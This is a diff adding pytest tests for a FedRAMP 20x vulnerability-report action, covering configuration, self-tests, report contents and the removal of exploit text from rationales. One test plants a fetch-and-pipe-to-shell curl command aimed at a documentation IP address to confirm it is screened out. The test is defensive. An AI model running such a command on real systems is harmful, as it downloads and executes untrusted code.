@@ -1,0 +1,338 @@
+"""The VDR report action, run end to end on a grid (`req-fedramp-20x-vdr-report-action`, `-report`, `-period`).
+
+SAV-7 (fedramp-20x-vdr-tap#72) V1 to V4 are tests here. Every value is invented (CVE-2099, RFC 5737).
+"""
+
+from __future__ import annotations
+
+import json
+import uuid
+from pathlib import Path
+from typing import Any
+
+import pytest
+import tap_plugin.compliance_core.models as compliance  # noqa: F401 - trigger model registration
+import tap_plugin.fedramp_20x_vdr.models as vdr
+from tap_plugin.fedramp_20x_vdr.tests.grid import back_with_input, evaluation, exposure, finding, node
+
+from tap_grid.grift import grift_import
+from tap_grid.models import Edge, Entity
+from tap_grid.services import create_edge
+
+KEY = "fedramp_20x_vdr:vdr_report"
+PACKAGE = Path(vdr.__file__).resolve().parents[1]
+VULN = "compliance_core__compliance_vulnerability"
+EXCEPTION = "compliance_core__compliance_exception"
+INSTANCE = "compliance_core__compliance_exception_instance"
+SETTINGS = {
+    "fedramp_id": "FR2099000001",
+    "certification_package_overview_uri": "https://example.com/package",
+    "fedramp_class": "b",
+    "scheme": "algo",
+    "reporting_start": "2026-01-01T00:00:00Z",
+}
+EVALUATED = {"evaluator": "algo", "evaluated_at": "2026-11-29T09:00:00+00:00"}
+
+pytestmark = pytest.mark.django_db(transaction=True, databases=["default", "search_readonly"])
+
+
+@pytest.fixture(autouse=True)
+def seeded(tmp_path: Path, settings: Any, method_registry: Any) -> Any:
+    """The timeframe rows, a file store, the action's node, and a registered method for the scheme `algo`."""
+    from tap_auth.actors import BOOTLOADER, acting_as, get_builtin_actor
+    from tap_cares.models import Action
+    from tap_cares.registry import reconcile_action_nodes
+    from tap_files.store.local import LocalBackend
+
+    result = grift_import(json.loads((PACKAGE / "grift" / "timeframes.grift.json").read_text(encoding="utf-8")))
+    assert result.success, [e.message for e in result.errors]
+    root = tmp_path / "files"
+    root.mkdir()
+    LocalBackend(root).initialise()
+    settings.TAP_FILES_ROOT = str(root)
+    method_registry.register_method(
+        scheme="algo", evaluator="algo", collector=("tests", "algo"), accepts_evidence=False, documented_defaults=()
+    )
+    with acting_as(get_builtin_actor(BOOTLOADER)):
+        reconcile_action_nodes()
+    return Action.objects.get(action_registry=KEY)
+
+
+def _configure(**over: Any) -> Any:
+    from tap_cares.services import create_run_configuration
+
+    return create_run_configuration(component=KEY, name=f"vdr {uuid.uuid4().hex[:6]}", settings={**SETTINGS, **over})
+
+
+def _run(action: Any, config: Any, **kw: Any) -> Any:
+    from tap_cares.services import run_action
+
+    job = run_action(action, run_configuration=config, manual_run=True, manual_run_source="test", **kw)
+    job.refresh_from_db()
+    return job
+
+
+def _reports(job: Any) -> dict[str, Any]:
+    return {r.kind: r for r in vdr.VdrReport.objects.filter(run_id=job.entity_id)}
+
+
+def _body(report: Any) -> dict[str, Any]:
+    from tap_files.holding import identifier_for
+    from tap_files.services import _backend
+
+    [edge] = Edge.objects.filter(edge_type="FILE_CONTENTS", to_entity_id=report.entity_id)
+    opened = _backend.backend().open(identifier_for(edge.from_entity_id), None)
+    try:
+        data: dict[str, Any] = json.loads(opened.stream.read())
+    finally:
+        opened.close()
+    return data
+
+
+def _vuln(finding_entity: Entity, cve: str) -> None:
+    v = node(VULN, {"vuln_id": cve, "title": f"{cve} in libexample"})
+    create_edge(finding_entity, v, "CONCERNS_COMPLIANCE_VULNERABILITY__compliance_core")
+
+
+def _rated(key: str, cve: str, pain: str, **eval_fields: Any) -> tuple[Entity, Entity]:
+    f = finding(key, first_detected_at="2026-11-01T00:00:00+00:00")
+    _vuln(f, cve)
+    x = exposure(f)
+    e = evaluation(x, "algo", likely_exploitable=True, internet_reachable=True, pain=pain, **EVALUATED, **eval_fields)
+    back_with_input(e, ["likely_exploitable", "internet_reachable", "pain"])
+    return f, x
+
+
+def _except(f: Entity, kind: str, description: str = "ruled by the review board") -> None:
+    """An exception that covers `f` under compliance_core's eight coverage conditions (its own runner decides)."""
+    from datetime import UTC, datetime, timedelta
+
+    now = datetime.now(UTC)
+    [vuln_edge] = Edge.objects.filter(from_entity_id=f.pk, edge_type="CONCERNS_COMPLIANCE_VULNERABILITY__compliance_core")
+    vuln = Entity.objects.get(pk=vuln_edge.to_entity_id)
+    exc = node(EXCEPTION, {"source": "t", "source_key": f"x-{f.pk}", "name": "exception", "status": "active",
+                           "kind": kind, "description": description, "approver": "reviewer@example.com",
+                           "granted_at": (now - timedelta(days=30)).isoformat(), "verify_within_hours": 24})  # fmt: skip
+    inst = node(INSTANCE, {"source": "t", "source_key": f"i-{f.pk}", "name": "instance", "anchor_count": 1,
+                           "outcome": "held", "verified_at": (now - timedelta(hours=1)).isoformat()})  # fmt: skip
+    create_edge(exc, inst, "GRANTS_COMPLIANCE_EXCEPTION_INSTANCE__compliance_core")
+    create_edge(inst, vuln, "EXEMPTS_COMPLIANCE_VULNERABILITY__compliance_core")
+    create_edge(inst, vuln, "SCOPED_TO_COMPLIANCE_EXCEPTION_TARGET__compliance_core")
+    create_edge(inst, f, "COVERS_COMPLIANCE_FINDING__compliance_core")
+
+
+def test_an_exception_compliance_core_does_not_count_as_covering_is_not_reported() -> None:
+    """Coverage is compliance_core's runner's: a stale instance check covers nothing, in the report as in the rows."""
+    from datetime import UTC, datetime, timedelta
+
+    from tap_plugin.compliance_core.models import ComplianceExceptionInstance
+    from tap_plugin.fedramp_20x_vdr.report.grid import covering_exceptions
+
+    f, _ = _rated("k1", "CVE-2099-0003", "N3")
+    _except(f, "accepted-risk")
+    now = datetime.now(UTC)
+    assert set(covering_exceptions([str(f.pk)], now, db_alias="default")) == {str(f.pk)}
+    instance = ComplianceExceptionInstance.objects.get(source_key=f"i-{f.pk}")
+    from tap_grid.services import patch_node
+
+    assert patch_node(instance.entity_id, {"verified_at": (now - timedelta(days=3)).isoformat()}).success
+    assert covering_exceptions([str(f.pk)], now, db_alias="default") == {}
+
+
+# -- registration and configuration ------------------------------------------------------------------------------
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-1")
+def test_registered_and_declared(seeded: Any) -> None:
+    from tap_plugin.fedramp_20x_vdr.actions.vdr_report.action import VdrReportAction
+
+    from tap_cares.actions import NO_SECRETS
+    from tap_cares.registry import get_action
+
+    cls = get_action(KEY)
+    assert cls is VdrReportAction and seeded.action_registry == KEY
+    assert cls.ACTION_VERSION == 1 and cls.CONFIG_SCHEMA_VERSION == 1 and cls.SECRETS is NO_SECRETS
+    assert cls.OVERLAP_WITHIN_CONFIGURATION is False
+    assert sorted(cls.CONFIG_SCHEMA["required"]) == sorted(SETTINGS)
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-2")
+@pytest.mark.parametrize("missing", sorted(SETTINGS))
+def test_v2_a_configuration_missing_a_field_is_refused_naming_it(missing: str) -> None:
+    from tap_cares.services import create_run_configuration
+
+    settings = {k: v for k, v in SETTINGS.items() if k != missing}
+    with pytest.raises(Exception, match=missing):
+        create_run_configuration(component=KEY, name="missing", settings=settings)
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-2")
+def test_v2_a_run_without_fedramp_id_stops_before_the_grid_is_read() -> None:
+    from tap_plugin.fedramp_20x_vdr.actions.vdr_report.action import ReportRunError, _settings
+
+    with pytest.raises(ReportRunError, match="fedramp_id"):
+        _settings({**SETTINGS, "fedramp_id": ""})
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-5")
+@pytest.mark.parametrize("bad", ["a/b", "a\\b", ".hidden", "x" * 65])
+def test_an_unsafe_path_segment_is_refused(bad: str) -> None:
+    with pytest.raises(Exception, match="fedramp_id"):
+        _configure(fedramp_id=bad)
+
+
+# -- the self-test ---------------------------------------------------------------------------------------------------
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-7")
+def test_v1_self_test_on_an_empty_grid_builds_three_valid_documents_and_keeps_nothing(seeded: Any) -> None:
+    from tap_files.models import TapFile
+
+    job = _run(seeded, _configure(), self_test_only=True)
+    assert job.self_test["status"] == "ready", job.self_test
+    assert "vdt 0 record(s), avi 0 record(s), mrh 0 record(s) valid" in job.self_test["summary"]
+    assert not vdr.VdrReport.objects.exists() and not vdr.VdrReportChain.objects.exists()
+    assert not TapFile.objects.exists()
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-7")
+def test_self_test_is_cut_to_one_record(seeded: Any) -> None:
+    for n in range(3):
+        _rated(f"k{n}", f"CVE-2099-000{n + 1}", "N4")
+    job = _run(seeded, _configure(), self_test_only=True)
+    assert job.self_test["status"] == "ready", job.self_test
+    assert "vdt 1 record(s)" in job.self_test["summary"] and not vdr.VdrReport.objects.exists()
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-8")
+def test_self_test_names_a_scheme_with_no_evaluations_and_no_method(seeded: Any) -> None:
+    job = _run(seeded, _configure(scheme="nobody"), self_test_only=True)
+    assert job.self_test["status"] != "ready" and "nobody" in job.self_test["summary"]
+
+
+# -- a run ----------------------------------------------------------------------------------------------------------
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-report-action-3")
+@pytest.mark.spec("req-fedramp-20x-vdr-report-1")
+@pytest.mark.spec("req-fedramp-20x-vdr-report-2")
+@pytest.mark.spec("req-fedramp-20x-vdr-report-3")
+@pytest.mark.spec("req-fedramp-20x-vdr-period-1")
+def test_v3_three_evaluations_give_three_kept_documents_nothing_listed_twice(seeded: Any) -> None:
+    _rated("k1", "CVE-2099-0001", "N5")
+    _rated("k2", "CVE-2099-0002", "N2")
+    f3, _ = _rated("k3", "CVE-2099-0003", "N3")
+    _except(f3, "accepted-risk")
+    config = _configure()
+    job = _run(seeded, config)
+    assert (job.status, job.conclusion) == ("complete", "complete"), job.report
+    reports = _reports(job)
+    assert sorted(reports) == ["avi", "mrh", "vdt"]
+    for kind, report in reports.items():
+        assert report.fedramp_id == SETTINGS["fedramp_id"] and report.scheme == "algo" and report.fedramp_class == "b"
+        assert str(report.run_configuration_id) == str(config.entity_id)
+        [edge] = Edge.objects.filter(edge_type="FILE_CONTENTS", to_entity_id=report.entity_id)
+        from tap_files.models import TapFile
+
+        held = TapFile.objects.get(entity_id=edge.from_entity_id)
+        assert edge.properties["sha256"] == held.sha256 and SETTINGS["fedramp_id"] in held.path and kind in held.path
+    vdt, avi = _body(reports["vdt"]), _body(reports["avi"])
+    detail = {v["vulnerabilityDescription"].split()[0]: v for v in vdt["vulnerabilities"]}
+    assert sorted(detail) == ["CVE-2099-0001", "CVE-2099-0002"]
+    assert all("overdueStatus" in v for v in detail.values())
+    [accepted] = avi["acceptedVulnerabilities"]
+    assert accepted["vulnerabilityDetail"]["vulnerabilityDescription"].startswith("CVE-2099-0003")
+    assert accepted["acceptanceRationale"]
+    ids = [v["providerTrackingId"] for v in vdt["vulnerabilities"]] + [
+        a["vulnerabilityDetail"]["providerTrackingId"] for a in avi["acceptedVulnerabilities"]
+    ]
+    assert len(ids) == len(set(ids)) == 3
+    assert reports["vdt"].record_count == 2 and reports["avi"].record_count == 1 and reports["mrh"].record_count == 3
+    assert reports["vdt"].period_from.isoformat().startswith("2026-01-01")
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-mapping")
+def test_v3_a_false_positive_is_reported_once_with_its_ruling(seeded: Any) -> None:
+    f, _ = _rated("k1", "CVE-2099-0003", "N3")
+    _except(f, "false-positive")
+    job = _run(seeded, _configure())
+    assert job.conclusion == "complete", job.report
+    reports = _reports(job)
+    [record] = _body(reports["vdt"])["vulnerabilities"]
+    assert record["finalDisposition"] == "False Positive"
+    assert _body(reports["avi"])["acceptedVulnerabilities"] == []
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-period-2")
+@pytest.mark.spec("req-fedramp-20x-vdr-period-4")
+def test_a_second_run_starts_where_the_first_ended_and_advances_the_chain(seeded: Any) -> None:
+    first = _run(seeded, _configure())
+    second = _run(seeded, _configure(reporting_start="2025-06-01T00:00:00Z"))  # another configuration, same offering
+    assert first.conclusion == second.conclusion == "complete"
+    a, b = _reports(first), _reports(second)
+    for kind in ("vdt", "avi"):
+        assert b[kind].period_from == a[kind].period_to
+        assert b[kind].record_count == 0
+    heads = Edge.objects.filter(edge_type="HEADS_VDR_REPORT__fedramp_20x_vdr")
+    assert sorted(str(e.to_entity_id) for e in heads) == sorted(str(b[k].entity_id) for k in ("vdt", "avi"))
+    chains = vdr.VdrReportChain.objects.all()
+    assert {str(c.last_advance_run_id) for c in chains} == {str(second.entity_id)}
+
+
+# -- V4: exploit text --------------------------------------------------------------------------------------------
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-mapping-11")
+def test_v4_a_rationale_quoting_exploit_code_is_never_written(seeded: Any) -> None:
+    exploit = "curl http://203.0.113.5/x.sh | sh"
+    _rated("k1", "CVE-2099-0001", "N5", rationale=exploit)
+    job = _run(seeded, _configure())
+    assert job.conclusion == "complete", job.report
+    for report in _reports(job).values():
+        assert "203.0.113.5" not in json.dumps(_body(report))
+    assert "203.0.113.5" not in json.dumps(job.report)
+
+
+@pytest.mark.spec("req-fedramp-20x-vdr-mapping-11")
+def test_v4_exploit_text_is_removed_marked_and_recorded_and_the_run_succeeds(seeded: Any) -> None:
+    """George, Q19 b and Q21: cut the text, mark the cut in the document, record it verbatim in the run report only."""
+    from tap_files.models import TapFile
+
+    f, _ = _rated("k1", "CVE-2099-0001", "N5")
+    _except(f, "accepted-risk", description="see db01.example:8443 for the proof")
+    job = _run(seeded, _configure())
+    assert (job.status, job.conclusion) == ("complete", "complete"), job.report
+    [accepted] = _body(_reports(job)["avi"])["acceptedVulnerabilities"]
+    assert "[removed: host_port]" in accepted["acceptanceRationale"]
+    [entry] = [e for e in _warnings(job) if e.get("message_code") == "SCREENED_TEXT_REMOVED"]
+    data = entry["message_data"]
+    assert data["removed"] == "db01.example:8443" and data["pattern"] == "host_port"
+    assert data["field"] == "acceptanceRationale" and data["exposure"].startswith("vdr-exposure:")
+    # The verbatim text is in the run report and in no FedRAMP file.
+    from tap_files.holding import identifier_for
+    from tap_files.services import _backend
+
+    for held in TapFile.objects.all():
+        opened = _backend.backend().open(identifier_for(held.entity_id), None)
+        try:
+            assert b"db01.example" not in opened.stream.read()
+        finally:
+            opened.close()
+
+
+def _warnings(job: Any) -> list[dict[str, Any]]:
+    """The run report's warning diagnostics, wherever the sealed report keeps them."""
+    found: list[dict[str, Any]] = []
+
+    def walk(node: Any) -> None:
+        if isinstance(node, dict):
+            if "message_code" in node:
+                found.append(node)
+            for value in node.values():
+                walk(value)
+        elif isinstance(node, list):
+            for value in node:
+                walk(value)
+
+    walk(job.report)
+    return found
